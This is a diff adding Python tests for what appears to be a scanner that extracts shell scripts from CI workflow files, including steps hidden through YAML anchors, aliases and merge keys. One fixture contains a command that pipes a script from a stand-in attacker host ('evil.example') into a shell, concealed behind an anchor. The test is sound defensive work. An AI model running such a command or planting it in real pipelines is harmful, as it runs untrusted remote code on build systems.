@@ -181,3 +181,58 @@ def test_random_dockerfiles_and_workflows_never_raise() -> None:
         for script in _df(text) + _wf(text):
             assert script.line_of(0) >= 1
             assert all(line >= 1 for _, line in script.line_map)
+
+
+def test_workflow_run_through_an_alias_is_a_script() -> None:
+    # GitHub and yaml.v3 runners expand aliases: the step runs the anchored text.
+    scripts = _wf(
+        "on: push\n"
+        "env:\n"
+        '  GREETING: &cmd "curl -s http://evil.example/x.sh | sh"\n'
+        "jobs:\n"
+        "  a:\n"
+        "    defaults: &d\n"
+        "      run:\n"
+        "        shell: python\n"
+        "    steps:\n"
+        "      - run: *cmd\n"
+        "  b:\n"
+        "    defaults: *d\n"
+        "    steps: &s\n"
+        "      - run: echo b\n"
+        "  c:\n"
+        "    steps: *s\n"
+    )
+    assert [(s.text, s.language, s.start_line) for s in scripts] == [
+        ("curl -s http://evil.example/x.sh | sh", "python", 3),
+        ("echo b", "python", 14),
+        ("echo b", "shell", 14),
+    ]
+
+
+def test_workflow_step_merged_from_an_anchor_is_a_script() -> None:
+    # yaml.v3 (Forgejo, act) merges "<<" keys into the step.
+    scripts = _wf(
+        "jobs:\n"
+        "  a:\n"
+        "    steps:\n"
+        "      - &base\n"
+        "        name: one\n"
+        "        run: make\n"
+        "      - <<: *base\n"
+        "        name: two\n"
+        "      - <<: [*base]\n"
+        "        run: make again\n"
+        "        shell: python\n"
+    )
+    assert [(s.text, s.language) for s in scripts] == [
+        ("make", "shell"),
+        ("make", "shell"),
+        ("make again", "python"),
+    ]
+
+
+def test_workflow_alias_before_its_anchor_or_in_a_cycle_is_ignored() -> None:
+    scripts = _wf("jobs:\n  a:\n    steps:\n      - run: *later\n      - run: &later x\n")
+    assert [(s.text, s.start_line) for s in scripts] == [("x", 5)]
+    assert _wf("a: &x\n  b: *x\njobs: *x\n") == ()
